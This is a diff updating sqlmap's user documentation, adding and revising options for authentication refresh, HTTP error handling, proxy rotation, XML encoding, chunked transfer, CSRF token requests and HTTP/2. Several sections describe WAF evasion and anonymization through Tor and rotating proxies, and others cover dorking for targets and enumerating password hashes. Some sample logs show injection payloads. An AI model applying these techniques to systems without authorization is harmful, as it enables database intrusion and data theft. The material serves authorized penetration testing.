@@ -15,10 +15,10 @@ Options:
 
     -u URL, --url=URL   Target URL (e.g. "http://www.site.com/vuln.php?id=1")
     -d DIRECT           Connection string for direct database connection
-    -l LOGFILE          Parse target(s) from Burp or WebScarab proxy log file
+    -l LOGFILE          Parse target(s) from Burp, WebScarab or HAR log file
     -m BULKFILE         Scan multiple targets given in a textual file
     -r REQUESTFILE      Load HTTP request from a file
-    -g GOOGLEDORK       Process Google dork results as target URLs
+    -g DORK, --dork=..  Process search engine dork results as target URLs
     -c CONFIGFILE       Load options from a configuration INI file
     --openapi=OPENAP..  Derive targets from OpenAPI/Swagger (file/URL)
     --openapi-base=O..  Base URL for a host-less OpenAPI/Swagger spec
@@ -47,6 +47,7 @@ Options:
     --auth-type=AUTH..  HTTP authentication type (Basic, Digest, Bearer, ...)
     --auth-cred=AUTH..  HTTP authentication credentials (name:password)
     --auth-file=AUTH..  HTTP authentication PEM cert/private key file
+    --auth-refresh=A..  Run script to refresh authentication on HTTP 401
     --abort-code=ABO..  Abort on (problematic) HTTP error code(s) (e.g. 401)
     --ignore-code=IG..  Ignore (problematic) HTTP error code(s) (e.g. 401)
     --ignore-proxy      Ignore system default proxy settings
@@ -62,7 +63,7 @@ Options:
     --check-tor         Check to see if Tor is used properly
     --delay=DELAY       Delay in seconds between each HTTP request
     --timeout=TIMEOUT   Seconds to wait before timeout connection (default 30)
-    --retries=RETRIES   Retries when the connection timeouts (default 3)
+    --retries=RETRIES   Retries when the connection times out (default 3)
     --retry-on=RETRYON  Retry request on regexp matching content (e.g. "drop")
     --randomize=RPARAM  Randomly change value for given parameter(s)
     --safe-url=SAFEURL  URL address to visit frequently during testing
@@ -96,13 +97,12 @@ Options:
 
     -p TESTPARAMETER    Testable parameter(s)
     --skip=SKIP         Skip testing for given parameter(s)
-    --skip-static       Skip testing parameters that do not appear to be
-                        dynamic
+    --skip-static       Skip testing parameters that do not seem dynamic
     --param-exclude=..  Regexp to exclude parameters from testing (e.g. "ses")
     --param-filter=P..  Select testable parameter(s) by place (e.g. "POST")
     --dbms=DBMS         Force back-end DBMS to provided value
     --dbms-cred=DBMS..  DBMS authentication credentials (user:password)
-    --esperanto         Use the DBMS-agnostic enumeration engine
+    --esperanto         Use DBMS-agnostic enumeration engine
     --os=OS             Force back-end DBMS operating system to provided value
     --invalid-bignum    Use big numbers for invalidating values
     --invalid-logical   Use logical operations for invalidating values
@@ -136,12 +136,12 @@ Options:
     --time-sec=TIMESEC  Seconds to delay the DBMS response (default 5)
     --disable-stats     Disable the statistical model for detecting the delay
     --timeless          Use HTTP/2 timeless timing (faster, no delay)
+    --multi-bit         Use rendered rows to read several bits per request
     --union-cols=UCOLS  Range of columns to test for UNION query SQL injection
     --union-char=UCHAR  Character to use for bruteforcing number of columns
     --union-from=UFROM  Table to use in FROM part of UNION query SQL injection
     --union-values=U..  Column values to use for UNION query SQL injection
-    --dns-domain=DNS..  Domain name used for DNS exfiltration attack (or
-                        'interactsh' for zero-setup OOB)
+    --dns-domain=DNS..  Domain name for DNS exfiltration (or "interactsh")
     --second-url=SEC..  Resulting page URL searched for second-order response
     --second-req=SEC..  Load second-order HTTP request from file
 
@@ -161,11 +161,13 @@ Options:
     --current-user      Retrieve DBMS current user
     --current-db        Retrieve DBMS current database
     --hostname          Retrieve DBMS server hostname
+    --audit             Audit DBMS security configuration and capabilities
     --is-dba            Detect if the DBMS current user is DBA
     --users             Enumerate DBMS users
     --passwords         Enumerate DBMS users password hashes
     --privileges        Enumerate DBMS users privileges
     --roles             Enumerate DBMS users roles
+    --links             Enumerate DBMS links
     --dbs               Enumerate DBMS databases
     --tables            Enumerate DBMS database tables
     --columns           Enumerate DBMS database table columns
@@ -263,9 +265,10 @@ Options:
     --flush-session     Flush session files for current target
     --forms             Parse and test forms on target URL
     --fresh-queries     Ignore query results stored in session file
-    --gpage=GOOGLEPAGE  Use Google dork results from specified page number
+    --gpage=PAGE        Use dork results from specified page number
     --har=HARFILE       Log all HTTP traffic into a HAR file
     --hex               Use hex conversion during data retrieval
+    --mine-params       Mine for hidden (unlinked) GET parameters to test
     --output-dir=OUT..  Custom output directory path
     --parse-errors      Parse and display DBMS error messages from responses
     --preprocess=PRE..  Use given script(s) for preprocessing (request)
@@ -276,7 +279,7 @@ Options:
     --scope=SCOPE       Regexp for filtering targets
     --skip-heuristics   Skip heuristic detection of vulnerabilities
     --skip-waf          Skip heuristic detection of WAF/IPS protection
-    --table-prefix=T..  Prefix used for temporary tables (default: "sqlmap")
+    --table-prefix=T..  Prefix used for temporary tables (default "sqlmap")
     --test-filter=TE..  Select tests by payloads and/or titles (e.g. ROW)
     --test-skip=TEST..  Skip tests by payloads and/or titles (e.g. BENCHMARK)
     --time-limit=TIM..  Run with a time limit in seconds (e.g. 3600)
@@ -287,12 +290,16 @@ Options:
     These options can be used to test for non-SQL injection types
 
     --graphql           Test for GraphQL injection
+    --hql               Test for HQL/JPQL (Hibernate ORM) injection
+    --jwt               Audit JSON Web Tokens (JWT) for weaknesses
     --ldap              Test for LDAP injection
     --nosql             Test for NoSQL injection
-    --xpath             Test for XPath injection
+    --odata             Test for OData $filter injection
+    --sparql            Test for SPARQL injection
     --ssti              Test for server-side template injection
+    --xpath             Test for XPath injection
+    --xslt              Test for XSLT injection
     --xxe               Test for XML External Entity (XXE) injection
-    --hql               Test for HQL/JPQL (Hibernate ORM) injection
     --oob-server=OOB..  Out-of-band server for blind '--xxe'
     --oob-token=OOBT..  Authentication token for a self-hosted '--oob-server'
 
@@ -324,7 +331,7 @@ Options:
 
 Option: `-v`
 
-This option can be used to set the verbosity level of output messages. There are **seven** levels of verbosity. The default level is **1** in which information, warning, error, critical messages and Python tracebacks (if any occur) are displayed.
+This option can be used to set the verbosity level of output messages. There are **seven** levels of verbosity. The default level is **1** in which informational, warning, error and critical messages, and Python tracebacks (if any occur) are displayed.
 
 * **0**: Show only Python tracebacks, error and critical messages.
 * **1**: Show also information and warning messages.
@@ -334,8 +341,8 @@ This option can be used to set the verbosity level of output messages. There are
 * **5**: Show also HTTP responses' headers.
 * **6**: Show also HTTP responses' page content.
 
-A reasonable level of verbosity to understand what sqlmap does under the hood is level **2**, primarily for the detection phase and the take-over functionalities. Whereas if you want to see the SQL payloads the tools sends, level **3** is your best choice. This level is also recommended to be used when you feed the developers with a potential bug report. Make sure you send along with the standard output the traffic log file generated with option `-t`.
-In order to further debug potential bugs or unexpected behaviours, we recommend you to set the verbosity to level **4** or above. It should be noted that it is possible to set the verbosity by using the shorter version of this option where number of letters `v` inside the provided switch (instead of option) determines the verbosity level (e.g. `-v` instead of `-v 2`, `-vv` instead of `-v 3`, `-vvv` instead of `-v 4`, etc.)
+A reasonable level of verbosity to understand what sqlmap does under the hood is level **2**, primarily for the detection phase and the take-over functionalities. Whereas if you want to see the SQL payloads the tool sends, level **3** is your best choice. This level is also recommended to be used when you feed the developers with a potential bug report. Make sure you send along with the standard output the traffic log file generated with option `-t`.
+In order to further debug potential bugs or unexpected behaviours, we recommend you to set the verbosity to level **4** or above. It should be noted that it is possible to set the verbosity by using the shorter version of this option where the number of letters `v` inside the provided switch (instead of option) determines the verbosity level (e.g. `-v` instead of `-v 2`, `-vv` instead of `-v 3`, `-vvv` instead of `-v 4`, etc.)
 
 ## Target
 
@@ -345,7 +352,7 @@ At least one of these options has to be provided to set the target(s).
 
 Option: `-d`
 
-Run sqlmap against a single database instance. This option accepts a connection string in one of following forms: 
+Run sqlmap against a single database instance. This option accepts a connection string in one of the following forms: 
 
 * `DBMS://USER:PASSWORD@DBMS_IP:DBMS_PORT/DATABASE_NAME` (MySQL, Oracle, Microsoft SQL Server, PostgreSQL, etc.)
 * `DBMS://DATABASE_FILEPATH` (SQLite, Microsoft Access, Firebird, etc.)
@@ -361,7 +368,7 @@ er --dbs --users
 
 Option: `-u` or `--url`
 
-Run sqlmap against a single target URL. This option requires a target URL in following form: 
+Run sqlmap against a single target URL. This option requires a target URL in the following form: 
 
 `http(s)://targeturl[:port]/[...]`
 
@@ -376,14 +383,14 @@ $ python sqlmap.py -u "http://www.target.com/vuln.php?id=1" -f --banner --dbs -\
 
 Option: `-l`
 
-Rather than providing a single target URL, it is possible to test and inject against HTTP requests proxied through [Burp proxy](http://portswigger.net/suite/) or 
-[WebScarab proxy](http://www.owasp.org/index.php/Category:OWASP_WebScarab_Project). This option requires an argument, which is the proxy's HTTP requests log file.
+Rather than providing a single target URL, it is possible to test and inject against HTTP requests proxied through [Burp proxy](https://portswigger.net/suite/) or 
+[WebScarab proxy](https://www.owasp.org/index.php/Category:OWASP_WebScarab_Project). This option requires an argument, which is the proxy's HTTP requests log file.
 
 ### Scan multiple targets enlisted in a given textual file
 
 Option: `-m`
 
-Providing list of target URLs enlisted in a given bulk file, sqlmap will scan 
+Providing a list of target URLs enlisted in a given bulk file, sqlmap will scan 
 each of those one by one.
 
 Sample content of a bulk file provided as an argument to this option:
@@ -410,7 +417,7 @@ Option: `-r`
 
 One of the possibilities of sqlmap is loading of a raw HTTP request from a textual file. That way you can skip usage of a number of other options (e.g. setting of cookies, POSTed data, etc).
 
-Sample content of a HTTP request file provided as an argument to this option:
+Sample content of an HTTP request file provided as an argument to this option:
 
     POST /vuln.php HTTP/1.1
     Host: www.target.com
@@ -422,7 +429,7 @@ Note that if the request is over HTTPS, you can use this in conjunction with swi
 
 ### Parse target addresses from piped-input (i.e. `stdin`)
 
-Even though sqlmap already has capabilities for target crawling, in case the user has other preferences for such task, he can provide the target addresses as a piped-in input directly from some other tool of choice (e.g. [waybackurls](https://github.com/tomnomnom/waybackurls)). It should be noted that links will be automatically parsed from such content, thus there are no constraints for input format.
+Even though sqlmap already has capabilities for target crawling, in case the user has other preferences for such a task, they can provide the target addresses as a piped-in input directly from some other tool of choice (e.g. [waybackurls](https://github.com/tomnomnom/waybackurls)). It should be noted that links will be automatically parsed from such content, thus there are no constraints for input format.
 
 For example:
 
@@ -430,13 +437,13 @@ For example:
 waybackurls www.target.com | python sqlmap.py
 ```
 
-### Process Google dork results as target addresses
+### Process search engine dork results as target addresses
 
-Option: `-g`
+Option: `-g` or `--dork`
 
-It is also possible to test and inject on GET parameters based on results of your Google dork.
+It is also possible to test and inject on GET parameters based on results of your search engine dork (e.g. `inurl:".php?id=1"`).
 
-With this option sqlmap retrieves Google's first 100 results for the Google dork expression, and for each returned URL that carries GET parameters asks you whether you want to test and inject on it.
+With this option sqlmap sends the dork expression to a search engine, collects the resulting links from the first result page and, for each returned URL that carries GET parameters, asks you whether you want to test and inject on it. Search engines are tried in turn (currently DuckDuckGo, with Bing as a fallback) until one of them returns usable links, as they tend to block automated clients from time to time. If none of the results on a page has GET parameters to test, sqlmap will offer to move on to the next result page.
 
 For example:
 
@@ -507,10 +514,10 @@ Note that the HTTP `Cookie` header values are usually separated by a `;` charact
 
 If at any time during the communication, the web application responds with `Set-Cookie` headers, sqlmap will automatically use its value in all further HTTP requests as the `Cookie` header. sqlmap will also automatically test those values for SQL injection. This can be avoided by providing the switch `--drop-set-cookie` - sqlmap will ignore any coming `Set-Cookie` header.
 
-Vice versa, if you provide a HTTP `Cookie` header with option `--cookie` and the target URL sends an HTTP
+Vice versa, if you provide an HTTP `Cookie` header with option `--cookie` and the target URL sends an HTTP
 `Set-Cookie` header at any time, sqlmap will ask you which set of cookies to use for the following HTTP requests.
 
-Option `--live-cookies` can be used to provide a cookies file which will be used for loading of up-to-date values. This means that that same file will be read prior to each request to get the latest value for HTTP `Cookie` header.
+Option `--live-cookies` can be used to provide a cookies file which will be used for loading of up-to-date values. This means that the same file will be read prior to each request to get the latest value for HTTP `Cookie` header.
 
 There is also an option `--load-cookies` which can be used to provide a special file containing Netscape/wget formatted cookies.
 
@@ -540,7 +547,7 @@ Read below for details.
 
 Option: `--host`
 
-You can manually set HTTP `Host` header value. By default HTTP `Host` header is parsed from a provided target URL.
+You can manually set the HTTP `Host` header value. By default HTTP `Host` header is parsed from a provided target URL.
 
 Note that also the HTTP `Host` header is tested against SQL injection if the `--level` is set to **5**. Read below for details.
 
@@ -699,11 +706,68 @@ VA==
 -----END CERTIFICATE-----
 ```
 
+### Refresh expired authentication
+
+Option: `--auth-refresh`
+
+Longer runs (e.g. a full dump over a blind technique) can easily outlive the lifetime of a session token. Once the token expires, the target starts responding with HTTP error code 401 (Unauthorized) and the run would normally stop with a "not authorized" error. Option `--auth-refresh` lets you provide a Python script that knows how to obtain fresh credentials, so sqlmap can carry on where it stopped.
+
+The script has to contain a function `refresh()` callable without arguments, returning a (non-empty) dictionary of HTTP headers to be used from that moment on. sqlmap doesn't call it upfront, but only when the target responds with 401, after which the failed request is repeated once with the new headers. If the retried request gets 401 again (or the script fails or returns something unusable), sqlmap gives up rather than looping. Refreshed headers are sent only to the same origin (scheme, host and port) as the target URL, and are stripped when following a redirect to some other origin. Also, they can't be used to set headers like `Host`, `Content-Length`, `Transfer-Encoding`, `Connection` or `Proxy-Authorization`.
+
+Example of a refresh script (`refresh_auth.py`):
+
+```python
+import json
+from urllib.request import Request, urlopen
+
+def refresh():
+    req = Request("http://www.target.com/api/login", data=json.dumps({"username": "testuser", "password": "testpass"}).encode(), headers={"Content-Type": "application/json"})
+    token = json.loads(urlopen(req, timeout=10).read())["token"]
+    return {"Authorization": "Bearer %s" % token}
+```
+
+```
+$ python sqlmap.py -u "http://www.target.com/api/users?id=1" -H "Authorization: Bearer eyJhbGciOiJIUzI1NiJ9.e30.ZRrHA1JJJW8opsbCGfG_HACGpVUMN_a9IV7pAx_Zmeo" --auth-refresh=refresh_auth.py --dump
+```
+
+In case that the script is missing or doesn't provide a proper `refresh()`, sqlmap will tell you so and leave a template script in a temporary directory for you to start from.
+
 ### Ignore (problematic) HTTP error code
 
-Option `--ignore-code`
+Option: `--ignore-code`
 
 In case that you want to test the site that occasionally returns HTTP error code that causes problems to regular sqlmap run (e.g. 401 (Unauthorized)), while you want to ignore it and continue on with tests, you can use option `--ignore-code`
+
+### Abort on (problematic) HTTP error code
+
+Option: `--abort-code`
+
+The opposite of `--ignore-code`. Sometimes a certain HTTP error code is a clear signal that there is no point in continuing (e.g. 401 (Unauthorized) after your session has expired, or 403 (Forbidden) after your IP address has been blocked), and you would rather have sqlmap stop right away than send hundreds of useless requests. You can provide one or more such codes (e.g. `--abort-code=401,403`) and sqlmap will abort as soon as it sees any of them. Redirection codes count too, so something like `--abort-code=302` can be used for applications that redirect you to the login page once the session is gone.
+
+Example against a target emulating a WAF/IPS that responds with 500 (Internal Server Error) to an obviously malicious request:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/?id=1" --abort-code=500 --batch
+[...]
+[xx:xx:42] [INFO] testing connection to the target URL
+[xx:xx:42] [WARNING] turning off pre-connect mechanism because of incompatible server ('BaseHTTP/0.6 Python/3.12.3')
+[xx:xx:42] [INFO] checking if the target is protected by some kind of WAF/IPS
+[xx:xx:42] [CRITICAL] aborting due to detected HTTP code '500'
+[xx:xx:42] [WARNING] HTTP error codes detected during run:
+500 (Internal Server Error) - 1 times
+```
+
+Note that `--abort-code` takes precedence over `--auth-refresh`, meaning that with `--abort-code=401` the run will stop instead of trying to refresh the authentication.
+
+### Ignore redirection attempts
+
+Switch: `--ignore-redirects`
+
+By default, when the target responds with a redirection (e.g. 302 (Found)), sqlmap asks you whether you want to follow it (`got a 302 redirect to '...'. Do you want to follow? [Y/n]`). There are cases when following is just not wanted, like when every injected payload ends up redirecting to the same generic error page, making all responses look alike. By using this switch sqlmap won't ask, nor follow the `Location` header, but will rather use the redirection response itself (status code, headers and body) as the page content for further comparison.
+
+```
+$ python sqlmap.py -u "http://www.target.com/vuln.php?id=1" --ignore-redirects
+```
 
 ### HTTP(S) proxy
 
@@ -718,11 +782,23 @@ In case that you want to use (disposable) proxy list, skipping to the next proxy
 
 Switch `--ignore-proxy` should be used when you want to run sqlmap against a target part of a local area network by ignoring the system-wide set HTTP(S) proxy server setting.
 
+### Change proxy from a given list every N requests
+
+Option: `--proxy-freq`
+
+By default, when using a proxy list provided with option `--proxy-file`, sqlmap moves on to the next proxy only after the current one starts causing connection problems. If you would rather spread the traffic across all of them regardless (e.g. so that no single proxy address does too much of the talking toward the target), you can use option `--proxy-freq` to set the number of requests after which sqlmap should switch to the next proxy from the list (going round in circles). This option requires usage of `--proxy-file`.
+
+Example of switching to the next proxy after each 10 requests:
+
+```
+$ python sqlmap.py -u "http://www.target.com/vuln.php?id=1" --proxy-file=proxies.txt --proxy-freq=10
+```
+
 ### Tor anonymity network
 
 Switches and options: `--tor`, `--tor-port`, `--tor-type` and `--check-tor`
 
-If, for any reason, you need to stay anonymous, instead of passing by a single predefined HTTP(S) proxy server, you can configure a [Tor client](http://www.torproject.org/) together with [Privoxy](http://www.privoxy.org) (or similar) on your machine as explained in [Tor installation guides](https://www.torproject.org/docs/installguide.html.en). Then you can use a switch `--tor` and sqlmap will try to automatically set Tor proxy connection settings.
+If, for any reason, you need to stay anonymous, instead of passing by a single predefined HTTP(S) proxy server, you can configure a [Tor client](https://www.torproject.org/) together with [Privoxy](https://www.privoxy.org) (or similar) on your machine as explained in [Tor installation guides](https://www.torproject.org/docs/installguide.html.en). Then you can use the switch `--tor` and sqlmap will try to automatically set Tor proxy connection settings.
 
 In case that you want to manually set the type and port of used Tor proxy, you can do it with options `--tor-type` and `--tor-port` (e.g. `--tor-type=SOCKS5 --tor-port 9050`).
 
@@ -732,7 +808,7 @@ You are strongly advised to use `--check-tor` occasionally to be sure that every
 
 Option: `--delay`
 
-It is possible to specify a number of seconds to hold between each HTTP(S) request. The valid value is a float, for instance `0.5` means half a second. By default, no delay is set.
+It is possible to specify a number of seconds to wait between each HTTP(S) request. The valid value is a float, for instance `0.5` means half a second. By default, no delay is set.
 
 ### Seconds to wait before timeout connection
 
@@ -740,11 +816,35 @@ Option: `--timeout`
 
 It is possible to specify a number of seconds to wait before considering the HTTP(S) request timed out. The valid value is a float, for instance 10.5 means ten seconds and a half. By default **30 seconds** are set.
 
-### Maximum number of retries when the HTTP connection timeouts
+### Maximum number of retries when the HTTP connection times out
 
 Option: `--retries`
 
-It is possible to specify the maximum number of retries when the HTTP(S) connection timeouts. By default it retries up to **three times**.
+It is possible to specify the maximum number of retries when the HTTP(S) connection times out. By default it retries up to **three times**.
+
+### Ignore connection timeouts
+
+Switch: `--ignore-timeouts`
+
+Some targets simply don't respond to particular requests, for example when a payload causes a long running query on the back-end side, or when a reverse proxy cuts the connection with 504 (Gateway Timeout). By default, sqlmap treats such timeouts as connection problems, retrying the request (`--retries`) and eventually stopping with an error. If you know that this is just the way the target behaves, you can use switch `--ignore-timeouts`, and sqlmap will instead treat each timed out request as if it returned an empty page, without any retrying, and continue on with tests.
+
+```
+$ python sqlmap.py -u "http://www.target.com/vuln.php?id=1" --ignore-timeouts --timeout=10
+```
+
+### Retry request on matching content
+
+Option: `--retry-on`
+
+There are cases when the target doesn't signal a temporary problem with a proper HTTP error code, but returns a page with normal 200 (OK) status saying something like "server busy" or "please try again". Such responses would mess up the comparison done during detection and data retrieval. With option `--retry-on` you can provide a regular expression (matched case insensitively against the response content), and sqlmap will retry each request whose response matches it, up to the number of retries set by `--retries`. If you didn't set `--retries` yourself, its default value is automatically raised to make room for those retries:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/?id=1&security_level=1" -p id --retry-on="Request blocked"
+[...]
+[xx:xx:48] [WARNING] increasing default value for option '--retries' to 15 because option '--retry-on' was provided
+[xx:xx:48] [INFO] testing connection to the target URL
+[...]
+```
 
 ### Randomly change value for given parameter(s)
 
@@ -756,7 +856,7 @@ It is possible to specify parameter names whose values you want to be randomly c
 
 Option: `--scope`
 
-Rather than using all hosts parsed from provided logs with option `-l`, you can specify valid Python regular expression to be used for filtering desired ones.
+Rather than using all hosts parsed from provided logs with option `-l`, you can specify a valid Python regular expression to be used for filtering desired ones.
 
 Example of valid syntax:
 
@@ -768,7 +868,7 @@ $ python sqlmap.py -l burp.log --scope="(www)?\.target\.(com|net|org)"
 
 Options: `--safe-url`, `--safe-post`, `--safe-req` and `--safe-freq`
 
-Sometimes web applications or inspection technology in between destroys the session if a certain number of unsuccessful requests is performed. This might occur during the detection phase of sqlmap or when it exploits any of the blind SQL injection types. Reason why is that the SQL payload does not necessarily returns output and might therefore raise a signal to either the application session management or the inspection technology.
+Sometimes web applications or inspection technology in between destroy the session if a certain number of unsuccessful requests are performed. This might occur during the detection phase of sqlmap or when it exploits any of the blind SQL injection types. Reason why is that the SQL payload does not necessarily return output and might therefore raise a signal to either the application session management or the inspection technology.
 
 To bypass this limitation set by the target, you can provide any (or combination of) option:
 
@@ -777,31 +877,176 @@ To bypass this limitation set by the target, you can provide any (or combination
 * `--safe-req`: Load and use safe HTTP request from a file.
 * `--safe-freq`: Test requests between two visits to a given safe location.
 
-This way, sqlmap will visit every a predefined number of requests a certain _safe_ URL without performing any kind of injection against it.
+This way, sqlmap will visit a certain _safe_ URL every predefined number of requests without performing any kind of injection against it.
 
 ### Turn off URL encoding of parameter values
 
 Switch: `--skip-urlencode`
 
-Depending on parameter placement (e.g. GET) its value could be URL encoded by default. In some cases, back-end web servers do not follow RFC standards and require values to be send in their raw non-encoded form. Use `--skip-urlencode` in those kind of cases.
+Depending on parameter placement (e.g. GET) its value could be URL encoded by default. In some cases, back-end web servers do not follow RFC standards and require values to be sent in their raw non-encoded form. Use `--skip-urlencode` in those kinds of cases.
+
+### Turn off XML encoding of payloads
+
+Switch: `--skip-xmlencode`
+
+When testing SOAP/XML POST data, sqlmap by default encodes special characters inside its payloads (i.e. `&`, `<`, `>`, `"` and `'`) into XML entities (e.g. `&lt;`), so that the request body stays a well-formed XML document. There are cases though when the back-end code processes the XML data in some way that requires those characters to arrive raw. Use `--skip-xmlencode` in those kinds of cases.
+
+Example of a default (encoded) request body (with `-v 4`):
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/" --data='<request><param name="id" value="1"/></request>' -v 4
+[...]
+[xx:xx:29] [PAYLOAD] id'WWRNeQ<'">)HcqmYy
+[xx:xx:29] [TRAFFIC OUT] HTTP request [#6]:
+POST / HTTP/1.1
+[...]
+Content-length: 86
+
+<request><param name="id&apos;WWRNeQ&lt;&apos;&quot;&gt;)HcqmYy" value="1"/></request>
+```
+
+and the same one with switch `--skip-xmlencode`:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/" --data='<request><param name="id" value="1"/></request>' -v 4 --skip-xmlencode
+[...]
+[xx:xx:30] [PAYLOAD] id'zBupxZ<'">)AgJyNt
+[xx:xx:30] [TRAFFIC OUT] HTTP request [#6]:
+POST / HTTP/1.1
+[...]
+Content-length: 65
+
+<request><param name="id'zBupxZ<'">)AgJyNt" value="1"/></request>
+```
+
+### HTTP chunked transfer encoding
+
+Switch: `--chunked`
+
+Some web application firewalls (WAF) inspect only the "regular" POST body and can be fooled when the same data arrives using HTTP chunked transfer encoding. By using this switch, sqlmap will send its POST requests with header `Transfer-Encoding: chunked` (instead of `Content-Length`), splitting the body into small chunks of random sizes, each with a random chunk extension, and taking care that SQL keywords like `UNION`, `SELECT` or `FROM` never end up in a single chunk. As it only makes sense with request bodies, it requires usage of `--data`, `-r`, `--forms` or `--openapi`. In case that the target responds with 405 (Method Not Allowed) or 411 (Length Required), sqlmap will assume that the server doesn't support it and turn it off automatically.
+
+Example against a SQLite target (with `-v 5`):
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/" --data="id=1" --chunked -v 5
+[...]
+[xx:xx:28] [TRAFFIC OUT] HTTP request [#14]:
+POST / HTTP/1.1
+Cache-Control: no-cache
+User-Agent: Mozilla/5.0 (Windows NT 11.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.5
+Host: 192.168.30.7
+Accept-Encoding: gzip,deflate,br
+Content-Type: application/x-www-form-urlencoded; charset=utf-8
+Transfer-Encoding: chunked
+Connection: close
+
+5;utKxN
+id=1 
+4;ywy9q
+UNIO
+2;wfidX
+N 
+9;2PQlO
+ALL SELEC
+4;i0xId
+T NU
+5;42w6a
+LL,NU
+[...]
+```
 
 ### Bypass anti-CSRF protection
 
 Options: `--csrf-token`, `--csrf-url` and `--csrf-retries`
 
-Lots of sites incorporate anti-CSRF protection in form of tokens, hidden field values that are randomly set during each page response. sqlmap will automatically try to recognize and bypass that kind of protection, but there are options `--csrf-token` and `--csrf-url` that can be used to further fine tune it. Option `--csrf-token` can be used to set the name of the hidden value that contains the randomized token. This is useful in cases when web sites use non-standard names for such fields. Option `--csrf-url` can be used for retrieval of the token value from arbitrary URL address. This is useful if the vulnerable target URL doesn't contain the necessary token value in the first place, but it is required to extract it from some other location. When token retrieval is itself flaky, `--csrf-retries` sets how many times sqlmap will retry fetching a fresh token (default `0`).
+Lots of sites incorporate anti-CSRF protection in the form of tokens, hidden field values that are randomly set during each page response. sqlmap will automatically try to recognize and bypass that kind of protection, but there are options `--csrf-token` and `--csrf-url` that can be used to further fine tune it. Option `--csrf-token` can be used to set the name of the hidden value that contains the randomized token. This is useful in cases when web sites use non-standard names for such fields. Option `--csrf-url` can be used for retrieval of the token value from arbitrary URL address. This is useful if the vulnerable target URL doesn't contain the necessary token value in the first place, but it is required to extract it from some other location. When token retrieval is itself flaky, `--csrf-retries` sets how many times sqlmap will retry fetching a fresh token (default `0`).
+
+### Anti-CSRF token page request
+
+Options: `--csrf-method` and `--csrf-data`
+
+To get a fresh anti-CSRF token, sqlmap visits the target URL (or the one provided with `--csrf-url`) before each request using a plain GET. Some applications hand out tokens only as a response to a different kind of request, for example a POST toward some token endpoint. With option `--csrf-method` you can set the HTTP method to be used for that token page visit (e.g. `--csrf-method=POST`), while with option `--csrf-data` you can provide the (POST) data to be sent along with it. If `--csrf-url` is the same as the target URL and the method is POST, your original `--data` is sent there if `--csrf-data` is not provided. Both options require usage of `--csrf-token`.
+
+Example against a target expecting a POST request before handing out the token (with `-v 4`):
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/csrf" --data="id=1&csrf_token=1" --csrf-token=csrf_token --csrf-method=POST --csrf-data="action=refresh" -v 4
+[...]
+[xx:xx:44] [INFO] testing if POST parameter 'id' is dynamic
+[xx:xx:44] [PAYLOAD] 2525
+[xx:xx:44] [TRAFFIC OUT] HTTP request [#7]:
+POST /csrf HTTP/1.1
+[...]
+Content-Type: application/x-www-form-urlencoded; charset=utf-8
+Connection: keep-alive
+Content-length: 14
+
+action=refresh
+
+[xx:xx:44] [TRAFFIC OUT] HTTP request [#8]:
+POST /csrf HTTP/1.1
+[...]
+Content-Type: application/x-www-form-urlencoded; charset=utf-8
+Connection: keep-alive
+Content-length: 39
+
+id=2525&csrf_token=wVL93q4OyrTCdhKzMouU
+[...]
+```
 
 ### Force usage of SSL/HTTPS
 
 Switch: `--force-ssl`
 
-In case that user wants to force usage of SSL/HTTPS requests toward the target, he can use this switch. This can be useful in cases when urls are being collected by using option `--crawl` or when Burp log is being provided with option `-l`.
+In case the user wants to force usage of SSL/HTTPS requests toward the target, they can use this switch. This can be useful in cases when URLs are being collected by using option `--crawl` or when Burp log is being provided with option `-l`.
 
-### Evaluate custom python code during each request
+### Use HTTP/2
+
+Switch: `--http2`
+
+More and more targets are served by HTTP/2 capable front-ends, and some of them behave differently (or are reachable only) when spoken to in HTTP/2. By using this (experimental) switch, sqlmap sends all of its requests using its own built-in HTTP/2 client (no extra dependencies needed) instead of the regular HTTP/1.1. As HTTP/2 is negotiated during the TLS handshake (ALPN), this works only for `https://` targets (TLS 1.2 or newer). It can be used together with an HTTP(S) proxy (`--proxy`), but not with SOCKS proxies or `--tor`, and among the HTTP authentication types only `Basic` and `Bearer` are supported (no `Digest`, `NTLM` or `--auth-file`).
+
+Example against an HTTP/2 SQLite target (with `-v 5`):
+
+```
+$ python sqlmap.py -u "https://192.168.30.7/?id=1" --http2 -v 5
+[...]
+[xx:xx:01] [INFO] testing connection to the target URL
+[xx:xx:02] [TRAFFIC OUT] HTTP request [#1]:
+GET /?id=1 HTTP/2.0
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.12.5#dev (https://sqlmap.org)
+Host: 192.168.30.7
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+[xx:xx:02] [TRAFFIC IN] HTTP response [#1] (200 OK):
+content-length: 67
+content-type: text/html
+[xx:xx:02] [INFO] checking if the target is protected by some kind of WAF/IPS
+[...]
+```
+
+Note that this switch is not needed for the HTTP/2 timeless timing attack (switch `--timeless`, see the "HTTP/2 timeless timing" section in the Techniques chapter), as that one opens its own dedicated HTTP/2 connections.
+
+### Use HTTP/1.0
+
+Switch: `--http1.0`
+
+At the other end of the spectrum, there are still some old or embedded web servers (and the occasional picky proxy in between) that don't handle HTTP/1.1 requests well. By using this switch, sqlmap will send all of its requests as HTTP/1.0 (i.e. `GET /vuln.php?id=1 HTTP/1.0`). Keep in mind that HTTP/1.0 has no persistent connections by default, so each request will typically end up opening a new connection to the target.
+
+```
+$ python sqlmap.py -u "http://www.target.com/vuln.php?id=1" --http1.0
+```
+
+### Evaluate custom Python code during each request
 
 Option: `--eval`
 
-In case that user wants to change (or add new) parameter values, most probably because of some known dependency, he can provide to sqlmap a custom python code with option `--eval` that will be evaluated just before each request.
+In case the user wants to change (or add new) parameter values, most probably because of some known dependency, they can provide sqlmap with custom Python code using the option `--eval` that will be evaluated just before each request.
 
 Because `--eval` executes arbitrary Python, it is guarded against accidental (or config-file-smuggled) code execution: sqlmap will refuse to run unless the environment variable `SQLMAP_UNSAFE_EVAL=1` is explicitly set. For example:
 
@@ -844,7 +1089,7 @@ Switch: `--null-connection`
 
